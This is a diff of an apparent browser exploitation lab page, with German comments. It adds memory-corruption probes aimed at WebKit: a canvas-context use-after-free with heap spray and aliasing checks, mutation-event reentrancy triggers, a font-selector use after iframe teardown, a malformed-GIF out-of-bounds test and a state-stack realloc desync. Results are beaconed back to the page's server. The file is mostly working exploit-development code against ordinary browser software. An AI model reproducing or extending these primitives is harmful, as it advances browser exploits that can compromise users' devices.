@@ -20,12 +20,21 @@ window.addEventListener("unhandledrejection", function(e) {
 </script>
 <script>
 window.__EARLY_ERR_V2 = 1;
+// Copyright KernelKatio
+// Dedupe: identische JS-Fehler nur einmal beaconen (sonst flutet ein einziger Fall
+// wie der Scanner-Case "onerror" hunderte identische [JS-ERROR]-Beacons).
+window.__JSERR_SEEN = window.__JSERR_SEEN || {};
+function __jsErrOnce(kind, msg, where) {
+  var key = kind + "|" + msg + "@" + where;
+  var n = (window.__JSERR_SEEN[key] = (window.__JSERR_SEEN[key] || 0) + 1);
+  if (n > 1) return;
+  try { navigator.sendBeacon("/send_result", "[" + kind + "] " + msg + " @" + where); } catch (_) {}
+}
 window.onerror = function(m, s, l, c, e) {
-  var x = "[JS-ERROR] " + m + " @ " + s + ":" + l + ":" + c;
-  try { navigator.sendBeacon("/send_result", x); } catch (_) {}
+  __jsErrOnce("JS-ERROR", String(m), String(s) + ":" + l + ":" + c);
 };
 window.addEventListener("unhandledrejection", function(e) {
-  try { navigator.sendBeacon("/send_result", "[JS-REJECT] " + (e.reason && e.reason.message ? e.reason.message : e.reason)); } catch (_) {}
+  __jsErrOnce("JS-REJECT", String(e.reason && e.reason.message ? e.reason.message : e.reason), "");
 });
 </script>
 <meta charset="utf-8">
@@ -118,7 +127,7 @@ window.KL_FEATURES=function(){
   var r={ua:navigator.userAgent,jit:null,timing_ms:0,apis:{}};
   var t0=performance.now(),s=0; for(var i=0;i<100000;i++)s+=i;
   var t1=performance.now(); r.timing_ms=+(t1-t0).toFixed(2); r.jit=(t1-t0)<5?"likely_on":"likely_off";
-  ["WebAssembly","SharedArrayBuffer","OffscreenCanvas","AudioContext","FontFace","FinalizationRegistry","structuredClone"].forEach(function(k){r.apis[k]=typeof window[k]!=="undefined";});
+  ["WebAssembly","SharedArrayBuffer","OffscreenCanvas","AudioContext","BigInt64Array","FontFace","FinalizationRegistry","structuredClone"].forEach(function(k){r.apis[k]=typeof window[k]!=="undefined";});
   try{r.apis.WebGL=!!document.createElement("canvas").getContext("webgl");}catch(e){r.apis.WebGL=false;}
   try{r.apis.ResizableArrayBuffer=("resize" in ArrayBuffer.prototype);}catch(e){r.apis.ResizableArrayBuffer=false;}
   window.KL_FEAT_LAST=r; if(window.appendTerm)appendTerm("[BOOT] KL_FEATURES ok jit="+r.jit,true);
@@ -2662,7 +2671,8 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
       reentrancy_leak: function () { return AddrofProbe.strategy_reentrancyLeak(); },
       ab_pointer_scan: function () { return AddrofProbe.strategy_abPointerScan(); },
       state_stack_leak: function () { return AddrofProbe.strategy_stateStackLeak(); }
-    }
+    },
+    feature_gates: function () { return labFeatures(); }
   };
 
   var KerlapseDebug = {
@@ -3251,7 +3261,7 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
 
   function labFeatures() {
     var d = {};
-    var apis = ["WebAssembly", "SharedArrayBuffer", "OffscreenCanvas", "ImageDecoder", "VideoFrame", "FontFace", "ReadableStream", "structuredClone", "WeakRef", "FinalizationRegistry", "WebGLRenderingContext", "WebGL2RenderingContext", "Atomics"];
+    var apis = ["WebAssembly", "SharedArrayBuffer", "OffscreenCanvas", "AudioContext", "BigInt64Array", "ImageDecoder", "VideoFrame", "FontFace", "ReadableStream", "structuredClone", "WeakRef", "FinalizationRegistry", "WebGLRenderingContext", "WebGL2RenderingContext", "Atomics"];
     for (var i = 0; i < apis.length; i++) { try { d[apis[i]] = (typeof window[apis[i]] !== "undefined"); } catch (e) { d[apis[i]] = "ex"; } }
     d.crossOriginIsolated = !!window.crossOriginIsolated;
     d.deviceMemory = navigator.deviceMemory || null;
@@ -3259,6 +3269,10 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
     d.userAgent = navigator.userAgent.slice(0, 120);
     renderLabFeatures(d);
     labLog("API-Inventar: " + Object.keys(d).length + " Felder");
+    var gate = ["WebAssembly", "SharedArrayBuffer", "AudioContext", "BigInt64Array", "OffscreenCanvas"]
+      .map(function (k) { return k + "=" + (d[k] === true ? "ja" : "nein"); }).join(" ");
+    appendTerm("[F-GATE] " + gate, true);
+    try { sendBeaconResult("[F-GATE]", d, null, false); } catch (e) {}
     labSave({ test: "features", data: d, ts: Date.now() });
     return d;
   }
@@ -4363,7 +4377,7 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
   function now(){ try { return performance.now(); } catch(_) { return Date.now(); } }
   function store(){ try { return window.localStorage; } catch(_) { return null; } }
   function readJson(k, d){ try { var s = store() && store().getItem(k); return s ? JSON.parse(s) : d; } catch(_) { return d; } }
-  function writeJson(k, v){ try { var s = store(); if (s) s.setItem(k, JSON.stringify(v)); } catch(_){} }
+  function writeJson(k, v){ try { var s = store(); if (s) { s.setItem(k, JSON.stringify(v)); return true; } } catch(_){} return false; }
   function beacon(line){ try { navigator.sendBeacon("/send_result", String(line).slice(0, 240)); } catch(_){} }
   function d2hex(v){
     var f = new Float64Array(1), u = new Uint32Array(f.buffer);
@@ -4388,10 +4402,12 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
   function countAll(){ var k = 0; for (var c in classes) k += classes[c].n; return k; }
   function bytesPerClass(){ var o = {}; for (var c in classes) o[c] = classes[c].bytes; return o; }
 
-  function persist(){ writeJson(KEY_RING, ring.slice(-RING_KEEP)); writeJson(KEY_SEQ, seq); }
+  function persist(){ var ok = writeJson(KEY_RING, ring.slice(-RING_KEEP)) && writeJson(KEY_SEQ, seq); if (!ok) beacon("[KLF] persist FAILED seq=" + seq); return ok; }
   function event(tag, stage, payload, hex){
+    var pl = (payload === undefined) ? null : payload;
+    try { JSON.stringify(pl); } catch(_) { pl = "<<unserializable:" + (typeof pl) + ">>"; }
     var ev = { seq: ++seq, ts: Date.now(), tag: String(tag), stage: (stage == null) ? null : String(stage),
-               payload: (payload === undefined) ? null : payload };
+               payload: pl };
     if (hex) ev.hex = String(hex).slice(0, 400);
     ring.push(ev);
     if (ring.length > RING_MAX) ring.splice(0, ring.length - RING_MAX);
@@ -4585,8 +4601,9 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
     seq = readJson(KEY_SEQ, 0) || 0;
     ring = old.slice(-RING_KEEP);
     if (ring.length && ring[ring.length - 1].seq > seq) seq = ring[ring.length - 1].seq;
+    seq += 16; // Luecke: bis zu PERSIST_EVERY-1 nicht persistierte Seqs duerfen nach Reload nicht wiederverwendet werden
   } catch(_){}
-  try { var pend = readJson(KEY_SNAP, null); if (pend) { if (pend.seq > seq) seq = pend.seq; beacon("[KLF] resume pending seq=" + (pend.seq || 0) + " reason=" + (pend.reason || "?")); } } catch(_){}
+  try { var pend = readJson(KEY_SNAP, null); if (pend) beacon("[KLF] resume pending seq=" + (pend.seq || 0) + " reason=" + (pend.reason || "?")); } catch(_){}
 
   // Fehler-Telemetrie (KLT hoert ebenfalls - kein Konflikt)
   try { window.addEventListener("error", function(ev){ try { exception(ev && ev.error || new Error(ev && ev.message || "error"), "window.onerror"); } catch(_){} }); } catch(_){}
@@ -4651,7 +4668,7 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
   function now(){ try { return performance.now(); } catch(_) { return Date.now(); } }
   function store(){ try { return window.localStorage; } catch(_) { return null; } }
   function readJson(k, d){ try { var s = store() && store().getItem(k); return s ? JSON.parse(s) : d; } catch(_) { return d; } }
-  function writeJson(k, v){ try { var s = store(); if (s) s.setItem(k, JSON.stringify(v)); } catch(_){} }
+  function writeJson(k, v){ try { var s = store(); if (s) { s.setItem(k, JSON.stringify(v)); return true; } } catch(_){} return false; }
   function beacon(line){ try { navigator.sendBeacon("/send_result", String(line).slice(0, 240)); } catch(_){} }
   function klf(tag, stage, payload){ try { if (window.KLF && KLF.event) KLF.event(tag, stage, payload); } catch(_){} }
   function kltBegin(id){ try { if (window.KLT) KLT.begin(id); } catch(_){} }
@@ -4700,7 +4717,6 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
     b.unsafe.sort(function(x, y){ return x - y; });
     if (safe != null && safe > b.safe) b.safe = safe;
     for (var i = 0; i < b.unsafe.length; i++) if (b.unsafe[i] <= b.safe) b.safe = Math.max(0, b.unsafe[i] - 1);   // Crash senkt die Safe-Grenze
-    if (safe != null && b.safe > safe) b.safe = safe;   // nie ueber die gemessene Safe-Grenze behaupten
     b.src = { probeId: (state && state.probeId) || null, result: (unsafeVal != null) ? "crash@" + unsafeVal : "safe@" + safe, ts: Date.now() };
     bounds[kind] = b;
     writeJson(KEY_B, bounds);
@@ -4729,7 +4745,7 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
       if (rr && rr.crash) hi = mid; else lo = mid;
     }
     saveState({ probeId: probeId, kind: kind, phase: "done", pending: null });
-    return { kind: kind, safe: lo, unsafe: hi, steps: i + 1 + guard, bound: applyBound(kind, lo, hi) };
+    return { kind: kind, safe: lo, unsafe: hi, steps: i + guard, bound: applyBound(kind, lo, hi) };
   }
 
   // ---- 2) MEMORY-BUDGET-MANAGER ------------------------------------------------
@@ -4863,11 +4879,10 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
     if (isKnownUnsafe(cfg.params) && !cfg.canary) return { err: "unsafe parameter without canary", params: cfg.params };
     if (!budgetOk(cfg.estimate || 0)) return { err: "budget", budgetMB: BUDGET_MB, usedKB: trackedKB() };
     var p = probes[cfg.probeId], params = cfg.params || {};
-    var res = null, err = null, attempts = 0, made = 0, outcomes = {}, nondet = false;
+    var res = null, err = null, attempts = 0, outcomes = {}, nondet = false;
     var maxAtt = Math.min(MAX_ATTEMPTS, cfg.attempts || 1);
     var ctx = { hang: false }, wd = null;
     for (attempts = 0; attempts < maxAtt; attempts++) {
-      made++;
       saveState({ probeId: p.id, kind: cfg.kind || "maxIndex", phase: "run", pending: sig(params), attempt: attempts, lo: null, hi: null });
       kltBegin("klo-" + p.id);
       try { if (window.KLF && KLF.snapshot) KLF.snapshot({ reason: "klo:" + p.id }); } catch(_){}
@@ -4894,7 +4909,7 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
     nondet = Object.keys(outcomes).length > 1;
     saveState({ probeId: p.id, phase: "done", pending: null });
     return { probeId: p.id, outcome: scores[scores.length - 1].outcome, score: scores[scores.length - 1].score,
-             attempts: made, nondeterministic: nondet };
+             attempts: attempts, nondeterministic: nondet };
   }
   function report(probeId, params, rec, sc){
     var mem = memSnap();
@@ -5015,7 +5030,7 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
 // oder Shell: {"fn":"kl_canary_arm_name","args":["name","bug_262616"]}
 (function(){
   if (window.KLCANARY) return;
-  var NAMES = ["bug_262616", "bug_263794", "cve_2023_42950", "cve_2024_23213", "svg_smil_removal", "css_transition_reentrancy", "rab_transfer_race", "waapi_reentrancy", "svguse_filter_refs", "range_selection_exec", "msgport_transfer", "observer_reentrancy", "array_proxy_species", "xslt_processor", "named_properties", "waapi_target_removal", "svguse_href_layout", "range_selection_reentrant", "dsh_aliasing", "grad_uaf", "method_uaf", "ab_class", "waapi_deep", "svg_deep", "xslt_deep", "css_parser", "regexp_yarr", "intl_icu", "history_state", "error_stack", "blob_reader", "proxy_reflect", "history_clones", "two_uaf", "xml_lxgrow", "tzone_location", "error_instance", "fontface_status", "cve_40447", "motosquid_arw", "ab_vs_webcore", "moto_free_check", "paint_uaf", "worker_font_uaf", "style_builder_reent", "moto_webcore", "weakptr_write", "weakptr_sweep", "shadow_font_then", "gc_races", "fillstyle_canary", "fillstyle_min", "fillstyle_size", "imagedata_residual", "path2d_reclaim"];
+  var NAMES = ["bug_262616", "bug_263794", "cve_2023_42950", "cve_2024_23213", "svg_smil_removal", "css_transition_reentrancy", "rab_transfer_race", "waapi_reentrancy", "svguse_filter_refs", "range_selection_exec", "msgport_transfer", "observer_reentrancy", "array_proxy_species", "xslt_processor", "named_properties", "waapi_target_removal", "svguse_href_layout", "range_selection_reentrant", "dsh_aliasing", "grad_uaf", "method_uaf", "ab_class", "waapi_deep", "svg_deep", "xslt_deep", "css_parser", "regexp_yarr", "intl_icu", "history_state", "error_stack", "blob_reader", "proxy_reflect", "history_clones", "two_uaf", "xml_lxgrow", "tzone_location", "error_instance", "fontface_status", "cve_40447", "motosquid_arw", "ab_vs_webcore", "moto_free_check", "paint_uaf", "worker_font_uaf", "worker_font_uaf_carrier", "marker_rip_oracle", "w2_pattern_resize", "e4_read_control", "v25071", "style_builder_reent", "moto_webcore", "weakptr_write", "weakptr_sweep", "shadow_font_then", "gc_races", "fillstyle_canary", "fillstyle_min", "fillstyle_size", "imagedata_residual", "path2d_reclaim", "state_corrupt", "wrapper_teardown", "neighbor_oob", "header_desync", "stringimpl_read", "backing_fields", "native_reclaim", "backing_fields_deep", "byte_read_channel", "worker_teardown", "webcore_same_heap_spray", "stale_view_iframe", "multioffset_scan", "state_corrupt_control", "serializer_reentrancy_uaf", "state_corrupt_v2", "v25007", "v25008", "v25009", "v25010", "v25011", "v25012", "v25013", "v25014", "v25015", "v25016", "v25017"];
 
   function beacon(msg){
     try { navigator.sendBeacon("/send_result", msg); } catch(_) {}
@@ -6482,6 +6497,720 @@ setTimeout(function(){clearInterval(window.KL_FF15_TIMER);},30000);
     }
   }
 
+  // --- state_corrupt_v2: exakte Mehrfach-Kodierung des Reclaim-Index (H&RE H8, Pruefer-Empfehlung) ---
+  // Unterschied zu state_corrupt:
+  //  - Marker-Basis pro Lauf zufaellig (Date.now), nicht konstant 21000 -> Alt-Werte anderer Laeufe
+  //    koennen nicht in den Akzeptanzbereich fallen
+  //  - jedes Spray-Objekt kodiert seinen Index in DREI Feldern (lineWidth, miterLimit, globalAlpha)
+  //  - Index nur akzeptiert, wenn ALLE drei uebereinstimmen und exakt ganzzahlig sind
+  //  - readback ueber owner, nicht nur ueber alias
+  function tStateCorruptV2(){
+    if (!window.KL_V9_FIX || typeof window.KL_V9_FIX.triggerUAF !== "function") return "no KL_V9_FIX";
+    if (!document.createElement) return "no DOM";
+    var bag = [], out = [];
+    var MB = 40000 + ((Date.now() % 1000) * 10);   // zufaellige Basis pro Lauf
+    var N = 20;
+    function step(n, fn){ try { if (window.KLT) window.KLT.stage("sc2:" + n); } catch(_){} kfStage("sc2.step", { n: n }); try { out.push(n + ":" + String(fn()).slice(0, 30)); } catch(e) { out.push(n + "=ERR:" + (e && e.name)); } }
+    try {
+      KL_V9_FIX.reset(); KL_V9_FIX.triggerUAF();
+      var alias = window.alias; if (!alias) return "no alias " + out.join(" ");
+      bag.push(alias);
+      var spray = [];
+      for (var i = 0; i < N; i++) {
+        var c = document.createElement("canvas"); c.width = 8; c.height = 8;
+        var x = c.getContext("2d");
+        if (x) { try { x.lineWidth = MB + i; x.miterLimit = MB + i; x.globalAlpha = (MB + i) / 100000; } catch(_){} spray.push({ c: c, x: x }); bag.push(x, c); }
+      }
+      step("sprayed", function(){ return spray.length + " base=" + MB; });
+      step("stage-before-read", function(){ return "ok"; });
+      var lw = null, ml = null, ga = null;
+      try { lw = alias.lineWidth; } catch(_){}
+      try { ml = alias.miterLimit; } catch(_){}
+      try { ga = alias.globalAlpha; } catch(_){}
+      step("alias-read", function(){ return "lw=" + lw + " ml=" + ml + " ga=" + ga; });
+      var idx = -1, reason = "no-match";
+      if (typeof lw === "number" && typeof ml === "number" && typeof ga === "number") {
+        var a = Math.round(lw - MB), b = Math.round(ml - MB), g = Math.round(ga * 100000 - MB);
+        if (Math.floor(lw) === lw && Math.floor(ml) === ml && Math.abs(a - b) < 0.001 && Math.abs(a - g) < 0.001 && a >= 0 && a < N) { idx = a; reason = "three-fields-agree"; }
+        else reason = "inconsistent a=" + a + " b=" + b + " g=" + g;
+      }
+      step("reclaim", function(){ return "idx=" + idx + " (" + reason + ")"; });
+      if (idx >= 0) {
+        var owner = spray[idx].x;
+        step("owner-check", function(){ return "lw=" + owner.lineWidth + " ml=" + owner.miterLimit; });
+        // E2 (H&RE-C-Review): Aliasing wirklich erreichbar? Ueber den NEUEN Owner schreiben,
+        // ueber die ALTE Referenz (alias) lesen. Eindeutiger Wert schliesst Zufall aus.
+        var uniq = MB + 111.111;
+        step("bidir-write-owner", function(){ owner.lineWidth = uniq; return uniq; });
+        step("bidir-read-alias", function(){ var got = alias.lineWidth; return (Math.abs(got - uniq) < 0.001) ? "BIDIRECTIONAL-YES" : ("bidirectional-no got=" + got); });
+        step("write-dash", function(){ alias.setLineDash([1.5, 2.5, 3.5]); return owner.getLineDash().length; });
+        step("verdict", function(){ return "PASS-exact-idx-" + idx; });
+      } else {
+        step("verdict", function(){ return "FAIL-no-exact-idx"; });
+      }
+      return out.join(" ");
+    } finally { try { KL_V9_FIX.reset(); } catch(_){} bag.length = 0; }
+  }
+
+  // --- v25007: Legacy-DOM-Mutation-Event-Praesenz (entscheidet die V25007-Familie) ---
+  // rev013/1405-Pack: Reentrancy-UAFs ueber DOM Mutation Events. Wenn auf 14.22
+  // kein Event feuert, ist die Familie inert. Hier nur Praesenz + welche Typen feuern.
+  function tV25007(){
+    var out = [], fired = {}, bag = [];
+    var host = document.createElement("div");
+    try { document.body.appendChild(host); } catch(e) { return "no-body"; }
+    bag.push(host);
+    var TYPES = ["DOMNodeInserted", "DOMNodeRemoved", "DOMSubtreeModified", "DOMAttrModified", "DOMCharacterDataModified"];
+    for (var t = 0; t < TYPES.length; t++) (function(tn){
+      try { host.addEventListener(tn, function(){ fired[tn] = (fired[tn] || 0) + 1; }, false); }
+      catch(e) { fired[tn] = "ERR:" + (e && e.name); }
+    })(TYPES[t]);
+    var child = document.createElement("span");
+    try { host.appendChild(child); } catch(_){}
+    try { child.setAttribute("data-x", "1"); } catch(_){}
+    try { child.textContent = "abc"; } catch(_){}
+    try { if (child.firstChild) child.firstChild.data = "xyz"; } catch(_){}
+    try { host.removeChild(child); } catch(_){}
+    var ctor = "no";
+    try { ctor = (typeof MutationEvent === "function") ? "yes" : "no"; } catch(_){}
+    var any = 0;
+    for (var k in fired) { out.push(k + "=" + fired[k]); if (typeof fired[k] === "number" && fired[k] > 0) any = 1; }
+    try { document.body.removeChild(host); } catch(_){}
+    return "MutationEvent-ctor:" + ctor + " anyFired:" + any + " " + out.join(" ");
+  }
+
+  // --- v25008: Text::splitText Reentrancy (Mutation-Event-Familie) ---
+  // splitText feuert Mutation-Events; im Handler erneut splitText = Reentrancy
+  // in die CharacterData-Mutation. Guard verhindert Endlosrekursion.
+  function tV25008(){
+    if (!document.createTextNode) return "no createTextNode";
+    var out = [], host = document.createElement("div");
+    try { document.body.appendChild(host); } catch(e) { return "no-body"; }
+    var tn = document.createTextNode("abcdefghij");
+    host.appendChild(tn);
+    var fires = 0, reentered = 0, guard = 0, splitErr = null;
+    function handler(){
+      fires++;
+      if (guard) return;
+      guard = 1;
+      try {
+        try { if (window.KLT) window.KLT.stage("v8:reenter-f" + fires); } catch(_){}
+        if (fires === 1) { var part = tn.splitText(3); reentered++; out.push("inner-split:" + String(part && part.data).slice(0, 12)); }
+      } catch(e) { splitErr = (e && e.name) || String(e); out.push("inner=ERR:" + splitErr); }
+      finally { guard = 0; }
+    }
+    host.addEventListener("DOMCharacterDataModified", handler, false);
+    host.addEventListener("DOMSubtreeModified", handler, false);
+    try { if (window.KLT) window.KLT.stage("v8:outer-split"); } catch(_){}
+    try { tn.splitText(5); } catch(e) { out.push("outer=ERR:" + (e && e.name)); }
+    try { host.removeEventListener("DOMCharacterDataModified", handler, false); host.removeEventListener("DOMSubtreeModified", handler, false); } catch(_){}
+    try { document.body.removeChild(host); } catch(_){}
+    return "fires:" + fires + " reentered:" + reentered + " innerErr:" + (splitErr || "-") + " " + out.join(" ");
+  }
+
+  // --- v25009..v25013: Mutation-Event-Reentrancy-Familie (CharacterData, Attr, Range, normalize, setAttributeInternal) ---
+  // Gleiches Muster wie v25008: aeussere Mutation feuert ein Event, der Handler
+  // mutiert erneut (guard gegen Rekursion). Page-Tod/Exception wird klassifiziert.
+  function tMutationReent(kind){
+    if (!document.createTextNode) return "no createTextNode";
+    var out = [], host = document.createElement("div");
+    try { document.body.appendChild(host); } catch(e) { return "no-body"; }
+    var fires = 0, reentered = 0, guard = 0, innerErr = null, innerRes = null;
+    var node = null, attrEl = null, range = null, textA = null, textB = null;
+    try {
+      if (kind === "v25009") { node = document.createTextNode("abcdefghij"); host.appendChild(node); }
+      if (kind === "v25010" || kind === "v25013") { attrEl = document.createElement("span"); attrEl.setAttribute("data-a", "1"); host.appendChild(attrEl); }
+      if (kind === "v25011") { node = document.createTextNode("0123456789"); host.appendChild(node); range = document.createRange(); range.setStart(node, 2); range.setEnd(node, 4); }
+      if (kind === "v25012") { textA = document.createTextNode("aaa"); textB = document.createTextNode("bbb"); host.appendChild(textA); host.appendChild(textB); }
+    } catch(e) { out.push("setup=ERR:" + (e && e.name)); }
+    function inner(){
+      if (kind === "v25009") { node.appendData("XYZ"); return "appendData"; }
+      if (kind === "v25010") { attrEl.setAttribute("data-a", "2"); return "setAttribute"; }
+      if (kind === "v25011") { if (range) { range.insertNode(document.createTextNode("!")); return "insertNode"; } return "no-range"; }
+      if (kind === "v25012") { host.normalize(); return "normalize"; }
+      if (kind === "v25013") { attrEl.setAttribute("data-b", "3"); return "setAttributeInternal"; }
+      return "?";
+    }
+    function handler(){
+      fires++;
+      if (guard) return; guard = 1;
+      try {
+        try { if (window.KLT) window.KLT.stage(kind + ":reenter-f" + fires); } catch(_){}
+        if (fires === 1) { innerRes = inner(); reentered++; }
+      } catch(e) { innerErr = (e && e.name) || String(e); }
+      finally { guard = 0; }
+    }
+    host.addEventListener("DOMSubtreeModified", handler, false);
+    try { if (window.KLT) window.KLT.stage(kind + ":outer"); } catch(_){}
+    try {
+      if (kind === "v25009") node.deleteData(0, 1);
+      else if (kind === "v25010") attrEl.setAttribute("data-a", "9");
+      else if (kind === "v25011" && range) range.insertNode(document.createTextNode("#"));
+      else if (kind === "v25012") host.normalize();
+      else if (kind === "v25013") attrEl.removeAttribute("data-a");
+    } catch(e) { out.push("outer=ERR:" + (e && e.name)); }
+    try { host.removeEventListener("DOMSubtreeModified", handler, false); } catch(_){}
+    try { document.body.removeChild(host); } catch(_){}
+    return "kind:" + kind + " fires:" + fires + " reentered:" + reentered + " inner:" + (innerRes || "-") + " innerErr:" + (innerErr || "-") + " " + out.join(" ");
+  }
+
+  // --- v25014: destruktive Mutation-Event-Reentrancy (der "Toeter"-Arm) ---
+  // Im Handler wird der gerade mutierte Node entfernt und danach auf dem
+  // abgehaengten Node weitergearbeitet (appendData, Range-Insert, normalize).
+  function tV25014(){
+    if (!document.createTextNode) return "no createTextNode";
+    var out = [], host = document.createElement("div");
+    try { document.body.appendChild(host); } catch(e) { return "no-body"; }
+    var a = document.createTextNode("abcdef"), b = document.createTextNode("ghij");
+    host.appendChild(a); host.appendChild(b);
+    var range = null;
+    try { range = document.createRange(); range.selectNodeContents(a); } catch(_){}
+    var fires = 0, guard = 0;
+    function handler(){
+      fires++;
+      if (guard) return; guard = 1;
+      try {
+        try { if (window.KLT) window.KLT.stage("v14:reenter-f" + fires); } catch(_){}
+        if (fires === 1) {
+          try { host.removeChild(a); out.push("removed-a"); } catch(e) { out.push("rm=ERR:" + (e && e.name)); }
+          try { a.appendData("DESTROY"); out.push("append-detached"); } catch(e) { out.push("ap=ERR:" + (e && e.name)); }
+          try { if (range) { range.insertNode(document.createTextNode("R")); out.push("range-insert-detached"); } } catch(e) { out.push("ri=ERR:" + (e && e.name)); }
+          try { host.normalize(); out.push("normalize-host"); } catch(e) { out.push("nm=ERR:" + (e && e.name)); }
+        }
+      } finally { guard = 0; }
+    }
+    host.addEventListener("DOMSubtreeModified", handler, false);
+    try { if (window.KLT) window.KLT.stage("v14:outer-split"); } catch(_){}
+    try { a.splitText(2); } catch(e) { out.push("outer=ERR:" + (e && e.name)); }
+    try { host.removeEventListener("DOMSubtreeModified", handler, false); } catch(_){}
+    try { document.body.removeChild(host); } catch(_){}
+    return "fires:" + fires + " " + out.join(" ");
+  }
+
+  // --- v25015: H12 - CSSFontSelector nach Kontext-Teardown benutzen ---
+  // Ein Canvas-Context aus einem iframe wird festgehalten; der iframe wird
+  // entfernt (Document-Teardown -> m_context WeakPtr null). Danach erzwingt
+  // ein Pictograph-measureText den Fallback-Pfad (CSSFontSelector.cpp:515).
+  function tV25015(){
+    if (!document.createElement) return "no DOM";
+    var out = [], host = document.createElement("div");
+    try { document.body.appendChild(host); } catch(e) { return "no-body"; }
+    var iframe = document.createElement("iframe");
+    try { host.appendChild(iframe); } catch(e) { return "no-iframe"; }
+    var idoc = null, ctx = null;
+    try { idoc = iframe.contentDocument; } catch(_){}
+    if (!idoc) { try { document.body.removeChild(host); } catch(_){} return "no-contentDoc"; }
+    try {
+      var cv = idoc.createElement("canvas"); cv.width = 4; cv.height = 4;
+      ctx = cv.getContext("2d");
+    } catch(e) { out.push("mk=ERR:" + (e && e.name)); }
+    if (!ctx) { try { document.body.removeChild(host); } catch(_){} return "no-ctx " + out.join(" "); }
+    var EMOJI = "\uD83D\uDE00";
+    try { ctx.font = "16px sans-serif"; out.push("before:" + ctx.measureText(EMOJI).width); } catch(e) { out.push("before=ERR:" + (e && e.name)); }
+    try { host.removeChild(iframe); iframe = null; idoc = null; } catch(e) { out.push("rm=ERR:" + (e && e.name)); }
+    for (var g = 0; g < 100; g++) { try { new ArrayBuffer(65536); } catch(_){} }
+    try { if (window.KLT) window.KLT.stage("v15:after-detach-read"); } catch(_){}
+    try { out.push("after:" + ctx.measureText(EMOJI).width); } catch(e) { out.push("after=ERR:" + (e && e.name)); }
+    try { ctx.fillText(EMOJI, 0, 0); out.push("fillText-ok"); } catch(e) { out.push("ft=ERR:" + (e && e.name)); }
+    try { document.body.removeChild(host); } catch(_){}
+    return out.join(" ");
+  }
+
+  // --- v25016: Decoder-OOB-Track (GIF Frame-Rect ueberdimensioniert) ---
+  // Nimmt ein gueltiges 1x1-GIF (LZW intakt) und patcht das Image-Descriptor-
+  // Frame-Rect (Breite/Hoehe) auf cfg.fw/cfg.fh. Decoder allokiert/blittet dann
+  // eine groessere Frame-Flaeche als der Screen. Async: Ergebnis per Beacon.
+  function tV25016(cfg){
+    cfg = (window.__V16_CFG && typeof window.__V16_CFG === "object") ? window.__V16_CFG : (cfg || {});
+    var fw = (typeof cfg.fw === "number" && cfg.fw > 0 && cfg.fw <= 0xffff) ? cfg.fw : 64;
+    var fh = (typeof cfg.fh === "number" && cfg.fh > 0 && cfg.fh <= 0xffff) ? cfg.fh : 64;
+    if (!window.Blob || !window.Image || !document.createElement) return "no image APIs";
+    var b64 = "R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7";
+    var bin;
+    try { bin = atob(b64); } catch(e) { return "atob=ERR:" + (e && e.name); }
+    var bytes = new Uint8Array(bin.length);
+    for (var i = 0; i < bin.length; i++) bytes[i] = bin.charCodeAt(i) & 0xff;
+    // Image Descriptor finden (0x2C nach Header + GCT): Frame-Rect patchen
+    var off = -1;
+    for (var k = 13; k < bytes.length - 9; k++) { if (bytes[k] === 0x2c) { off = k; break; } }
+    if (off < 0) return "no-image-descriptor";
+    bytes[off + 5] = fw & 0xff; bytes[off + 6] = (fw >> 8) & 0xff;   // width
+    bytes[off + 7] = fh & 0xff; bytes[off + 8] = (fh >> 8) & 0xff;   // height
+    if (typeof cfg.ox === "number") { bytes[off + 1] = cfg.ox & 0xff; bytes[off + 2] = (cfg.ox >> 8) & 0xff; }  // left
+    if (typeof cfg.oy === "number") { bytes[off + 3] = cfg.oy & 0xff; bytes[off + 4] = (cfg.oy >> 8) & 0xff; }  // top
+    var url = null, img = new Image();
+    function report(out) {
+      try { if (window.KLT) window.KLT.stage("v16:report"); } catch(_){}
+      try { navigator.sendBeacon("/send_result", JSON.stringify({ tag: "[V25016]", fw: fw, fh: fh, ox: cfg.ox, oy: cfg.oy, out: out })); } catch(_){}
+      try { if (window.appendTerm) appendTerm("[V25016] " + fw + "x" + fh + " " + out.join(" "), true); } catch(_){}
+    }
+    img.onload = function(){
+      var out = [];
+      try {
+        var cv = document.createElement("canvas"); cv.width = 1; cv.height = 1;
+        var cx = cv.getContext("2d");
+        try { cx.drawImage(img, 0, 0); out.push("draw-ok"); } catch(e) { out.push("draw=ERR:" + (e && e.name)); }
+        try { var d = cx.getImageData(0, 0, 1, 1).data; out.push("px=" + d[0] + "," + d[1] + "," + d[2] + "," + d[3]); } catch(e) { out.push("px=ERR:" + (e && e.name)); }
+        try { var big = cx.getImageData(-32, -32, 64, 64); out.push("big=" + big.width + "x" + big.height); } catch(e) { out.push("big=ERR:" + (e && e.name)); }
+      } finally { try { URL.revokeObjectURL(url); } catch(_){} report(out); }
+    };
+    img.onerror = function(){ try { URL.revokeObjectURL(url); } catch(_){} report(["img-error"]); };
+    try { url = URL.createObjectURL(new Blob([bytes], { type: "image/gif" })); img.src = url; }
+    catch(e) { return "src=ERR:" + (e && e.name); }
+    return "queued fw=" + fw + " fh=" + fh;
+  }
+
+  // --- v25017: State-Stack-Realloc-Desync waehrend laufender Operation ---
+  // setLineDash iteriert das Array-Argument und ruft Getter aus. Im Getter
+  // loesen wir save() x12 aus -> WTF::Vector<State> reallociert (alter Puffer
+  // wird frei), waehrend setLineDash noch laeuft. Danach AB-Spray + Readback.
+  function tV25017(){
+    if (!window.KL_V9_FIX || typeof KL_V9_FIX.triggerUAF !== "function") return "no KL_V9_FIX";
+    if (!document.createElement) return "no DOM";
+    var out = [], fires = 0, savesDone = 0, reenterErr = null;
+    try { KL_V9_FIX.reset(); KL_V9_FIX.triggerUAF(); } catch(_){}
+    var alias = window.alias;
